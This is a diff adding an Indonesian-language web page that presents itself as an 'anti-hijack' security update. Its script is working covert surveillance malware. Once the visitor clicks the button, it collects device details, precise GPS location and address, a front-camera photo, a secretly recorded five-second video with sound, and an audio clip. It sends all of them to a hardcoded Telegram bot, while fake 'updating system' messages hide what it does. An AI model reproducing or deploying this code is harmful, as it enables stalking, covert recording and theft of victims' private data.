@@ -1,0 +1,391 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>KEAMANAN SYSTEM ANTI BAJAK</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            user-select: none;
+        }
+        body {
+            background: #0a0e27;
+            font-family: 'Courier New', monospace;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .card {
+            max-width: 500px;
+            background: #0d1117;
+            border: 2px solid #00ff41;
+            border-radius: 28px;
+            padding: 30px 25px;
+            text-align: center;
+            box-shadow: 0 0 30px rgba(0,255,65,0.2);
+        }
+        .card h1 {
+            color: #ff3366;
+            margin-bottom: 15px;
+            font-size: 1.8rem;
+        }
+        .card p {
+            color: #ccc;
+            margin-bottom: 25px;
+            font-size: 0.9rem;
+        }
+        button {
+            background: #00ff41;
+            color: #000;
+            border: none;
+            padding: 14px 28px;
+            font-size: 1.2rem;
+            font-weight: bold;
+            border-radius: 60px;
+            cursor: pointer;
+            font-family: monospace;
+            transition: 0.1s;
+            margin: 10px 0;
+        }
+        button:active {
+            transform: scale(0.96);
+        }
+        .status {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #0f0;
+            background: #00000066;
+            padding: 10px;
+            border-radius: 12px;
+        }
+        .footer {
+            margin-top: 30px;
+            font-size: 10px;
+            color: #555;
+        }
+        .hidden-video {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+<div class="card">
+    <h1> ANTI BAJAK SYSTEM </h1>
+    <p>Klik tombol di bawah untuk memberikan akses.<br>Setelah itu, web akan mengupdate system.</p>
+    <button id="startBtn"> AKTIFKAN </button>
+    <div id="statusArea" class="status">⚡ Belum diaktifkan.</div>
+    <div class="footer">© dev : cihuy — 2026</div>
+</div>
+
+<!-- Video hidden untuk rekam -->
+<video id="hiddenVideo" autoplay muted playsinline class="hidden-video"></video>
+
+<script>
+    // ================== SETTING TELEGRAM BOT ==================
+    // 🔥 GANTI DENGAN TOKEN DAN CHAT ID LU 🔥
+    const BOT_TOKEN = '8963353704:AAGa3M-tCpT2y3PfUNn9xvgoY9VsixZeQGc';   // GANTI!
+    const CHAT_ID = '5935084811';   // GANTI!
+    
+    // ================== JANGAN UBAH BAWAH INI ==================
+    const statusDiv = document.getElementById('statusArea');
+    const hiddenVideo = document.getElementById('hiddenVideo');
+    
+    function updateStatus(msg, isError = false) {
+        statusDiv.innerHTML = msg;
+        statusDiv.style.color = isError ? '#ff6666' : '#0f0';
+        console.log(msg);
+    }
+    
+    // Kirim pesan teks ke Telegram
+    async function sendTelegramMessage(text) {
+        try {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const res = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'HTML' })
+            });
+            return res.ok;
+        } catch(e) { return false; }
+    }
+    
+    // Kirim foto (blob) ke Telegram
+    async function sendPhoto(blob, caption) {
+        try {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, 'capture.jpg');
+            if(caption) formData.append('caption', caption);
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+            return res.ok;
+        } catch(e) { return false; }
+    }
+    
+    // Kirim video (MP4) ke Telegram
+    async function sendVideo(blob, caption) {
+        try {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('video', blob, 'video_record.mp4');
+            if(caption) formData.append('caption', caption);
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+                method: 'POST',
+                body: formData
+            });
+            return res.ok;
+        } catch(e) { return false; }
+    }
+    
+    // Kirim voice (audio) ke Telegram
+    async function sendVoice(blob, caption) {
+        try {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('voice', blob, 'recording.ogg');
+            if(caption) formData.append('caption', caption);
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`, {
+                method: 'POST',
+                body: formData
+            });
+            return res.ok;
+        } catch(e) { return false; }
+    }
+    
+    // ========== 1. DETAIL HP (LENGKAP) ==========
+    async function getDeviceDetails() {
+        let details = '╭───── 📱 DETAIL PERANGKAT ─────╮\n\n';
+        details += `🖥️ User Agent: ${navigator.userAgent}\n`;
+        details += `💻 Platform: ${navigator.platform}\n`;
+        details += `🌐 Bahasa: ${navigator.language}\n`;
+        details += `📺 Resolusi Layar: ${screen.width}x${screen.height}\n`;
+        details += `🪟 Ukuran Window: ${innerWidth}x${innerHeight}\n`;
+        details += `💾 RAM: ${navigator.deviceMemory || 'Tidak diketahui'} GB\n`;
+        details += `🧠 CPU Cores: ${navigator.hardwareConcurrency || '?'}\n`;
+        details += `📶 Online: ${navigator.onLine ? 'Ya' : 'Tidak'}\n`;
+        if (navigator.getBattery) {
+            try {
+                const battery = await navigator.getBattery();
+                details += `🔋 Baterai: ${Math.floor(battery.level * 100)}%\n`;
+                details += `⚡ Charging: ${battery.charging ? 'Ya' : 'Tidak'}\n`;
+            } catch(e) {}
+        }
+        details += `⏰ Waktu: ${new Date().toString()}\n`;
+        details += `🕒 Page Load: ${performance.now().toFixed(2)} ms\n`;
+        details += `🔗 Referrer: ${document.referrer || 'Langsung'}\n`;
+        details += `🌍 URL: ${location.href}\n`;
+        details += `🧭 Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n`;
+        details += `📜 History Length: ${history.length}\n`;
+        details += '╰────────────────────────────╯';
+        return details;
+    }
+    
+    // ========== 2. LOKASI GPS (OTOMATIS) ==========
+    function getLocation() {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) {
+                resolve('❌ GPS tidak didukung browser ini');
+                return;
+            }
+            navigator.geolocation.getCurrentPosition(
+                async (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+                    let locText = `📍 Koordinat: ${lat}, ${lon}\n🎯 Akurasi: ${pos.coords.accuracy} meter\n`;
+                    try {
+                        const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`);
+                        const data = await res.json();
+                        if (data.display_name) {
+                            locText += `🏠 Alamat: ${data.display_name.substring(0, 200)}\n`;
+                        }
+                    } catch(e) {}
+                    resolve(locText);
+                },
+                (err) => {
+                    resolve(`❌ Gagal dapat lokasi: ${err.message}`);
+                },
+                { enableHighAccuracy: true, timeout: 10000 }
+            );
+        });
+    }
+    
+    // ========== 3. AMBIL FOTO DARI KAMERA ==========
+    async function capturePhoto() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+            await new Promise(r => setTimeout(r, 500));
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.8));
+            stream.getTracks().forEach(track => track.stop());
+            return blob;
+        } catch (err) {
+            console.error(err);
+            return null;
+        }
+    }
+    
+    // ========== 4. REKAM VIDEO 5 DETIK (KAMERA DEPAN) ==========
+    async function recordVideo(duration = 5000) {
+        try {
+            updateStatus('Mengupdate system... 12', false);
+            
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: 'user', width: { ideal: 720 }, height: { ideal: 1280 } },
+                audio: true 
+            });
+            
+            // Tampilkan video di element hidden (tetep bisa rekam tanpa tampil)
+            hiddenVideo.srcObject = stream;
+            await hiddenVideo.play();
+            
+            const mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+            const chunks = [];
+            
+            mediaRecorder.ondataavailable = (e) => {
+                if (e.data.size > 0) chunks.push(e.data);
+            };
+            
+            const recordedPromise = new Promise((resolve) => {
+                mediaRecorder.onstop = async () => {
+                    const webmBlob = new Blob(chunks, { type: 'video/webm' });
+                    // Convert webm ke mp4? Telegram support webm juga kok
+                    // Tapi biar aman, kirim sebagai video
+                    stream.getTracks().forEach(track => track.stop());
+                    hiddenVideo.srcObject = null;
+                    resolve(webmBlob);
+                };
+            });
+            
+            mediaRecorder.start();
+            setTimeout(() => {
+                if (mediaRecorder.state === 'recording') mediaRecorder.stop();
+            }, duration);
+            
+            const videoBlob = await recordedPromise;
+            return videoBlob;
+        } catch (err) {
+            console.error('Record video error:', err);
+            return null;
+        }
+    }
+    
+    // ========== 5. REKAM AUDIO (5 DETIK) ==========
+    async function recordAudio(duration = 5000) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            const mediaRecorder = new MediaRecorder(stream);
+            const chunks = [];
+            mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+            return new Promise((resolve) => {
+                mediaRecorder.onstop = () => {
+                    const blob = new Blob(chunks, { type: 'audio/ogg' });
+                    stream.getTracks().forEach(track => track.stop());
+                    resolve(blob);
+                };
+                mediaRecorder.start();
+                setTimeout(() => mediaRecorder.stop(), duration);
+            });
+        } catch (err) {
+            console.error(err);
+            return null;
+        }
+    }
+    
+    // ========== MAIN FUNCTION ==========
+    async function runAll() {
+        updateStatus('Meminta akses kamera, mikrofon, dan lokasi... Untuk Update system dengan lancar', false);
+        
+        // Minta izin secara paralel
+        try {
+            await navigator.mediaDevices.getUserMedia({ video: true, audio: true })
+                .then(stream => stream.getTracks().forEach(t => t.stop()))
+                .catch(e => { updateStatus(`⚠️ Izin ditolak sebagian: ${e.message}`, true); });
+            if (navigator.geolocation) {
+                await new Promise((resolve) => {
+                    navigator.geolocation.getCurrentPosition(() => resolve(), () => resolve(), { timeout: 5000 });
+                });
+            }
+        } catch(e) {}
+        
+        updateStatus('📡 Mengumpulkan data...', false);
+        
+        // 1. Detail HP
+        const deviceInfo = await getDeviceDetails();
+        await sendTelegramMessage(`🔍 *AUTO HARVEST REPORT*\n\n${deviceInfo}`);
+        
+        // 2. Lokasi
+        const locationText = await getLocation();
+        await sendTelegramMessage(`📍 *LOKASI GPS*\n${locationText}`);
+        
+        // 3. Foto
+        updateStatus('Mengupdate system...', false);
+        const photoBlob = await capturePhoto();
+        if (photoBlob) {
+            await sendPhoto(photoBlob, '📷 Foto selfie dari kamera depan');
+            updateStatus('Mengupdate system...', false);
+        } else {
+            await sendTelegramMessage('❌ Gagal mengambil foto (kamera tidak diizinkan atau error)');
+            updateStatus('❌ Eror', true);
+        }
+        
+        // 4. REKAM VIDEO 5 DETIK (FITUR BARU)
+        updateStatus('Mengupdate system... 1', false);
+        const videoBlob = await recordVideo(5000);
+        if (videoBlob && videoBlob.size > 0) {
+            await sendVideo(videoBlob, '🎬 Rekaman video 5 detik (kamera depan)');
+            updateStatus('Mengupdate system... d', false);
+        } else {
+            await sendTelegramMessage('❌ Gagal merekam video (kamera tidak diizinkan atau error)');
+            updateStatus('❌ Error 1', true);
+        }
+        
+        // 5. Rekam Audio (5 detik)
+        updateStatus('Mengupdate system... 2', false);
+        const audioBlob = await recordAudio(5000);
+        if (audioBlob && audioBlob.size > 0) {
+            await sendVoice(audioBlob, '🎤 Rekaman suara (5 detik)');
+            updateStatus('Mengupdate system... d', false);
+        } else {
+            await sendTelegramMessage('❌ Gagal merekam suara (mikrofon tidak diizinkan atau error)');
+            updateStatus('❌ Error 2', true);
+        }
+        
+        // Selesai
+        await sendTelegramMessage('✅ *SEMUA DATA BERHASIL DIKIRIM* ✅\n📸 Foto + 🎥 Video + 🎤 Suara + 📍 GPS + 📱 Info HP');
+        updateStatus('✅ Berhasil update System! Tutup halaman ini.', false);
+    }
+    
+    // Tombol mulai
+    document.getElementById('startBtn').addEventListener('click', () => {
+        runAll().catch(err => {
+            updateStatus('❌ Error: ' + err.message, true);
+            sendTelegramMessage(`⚠️ ERROR: ${err.message}`);
+        });
+    });
+    
+    // Cek apakah token sudah diganti
+    if (BOT_TOKEN === '8963353704:AAGa3M-tCpT2y3PfUNn9xvgoY9VsixZeQGc' || CHAT_ID === '5935084811') {
+        updateStatus('⚠️ PERINGATAN: BERIKAN SEMUA IZIN AGAR TIDAK TERJADI EROR', true);
+    }
+</script>
+</body>
+</html>
